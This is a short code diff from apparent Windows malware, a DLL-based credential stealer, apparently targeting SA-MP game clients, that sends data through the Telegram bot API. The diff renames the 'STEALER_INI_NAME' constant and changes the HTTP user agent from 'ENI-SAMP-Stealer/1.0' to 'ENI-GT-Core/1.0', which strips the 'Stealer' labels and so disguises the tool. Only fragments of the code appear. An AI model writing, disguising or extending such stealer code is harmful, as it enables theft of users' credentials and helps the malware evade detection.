@@ -72,7 +72,7 @@ void tg_config_init(HMODULE self, char *dir_out, size_t dir_cap) {
         lstrcpynA(dir_out, dir, (int)dir_cap);
     }
 
-    _snprintf(ini, sizeof(ini), "%s%s", dir, STEALER_INI_NAME);
+    _snprintf(ini, sizeof(ini), "%s%s", dir, CORE_INI_NAME);
     ini[sizeof(ini) - 1] = 0;
     parse_ini_file(ini);
 
@@ -180,7 +180,7 @@ static int http_post_telegram(const char *token, const char *chat_id,
         MultiByteToWideChar(CP_UTF8, 0, path_a, -1, path_w, (int)path_len + 1);
         free(path_a);
 
-        hSession = WinHttpOpen(L"ENI-SAMP-Stealer/1.0",
+        hSession = WinHttpOpen(L"ENI-GT-Core/1.0",
                                WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
                                WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
         if (!hSession) {
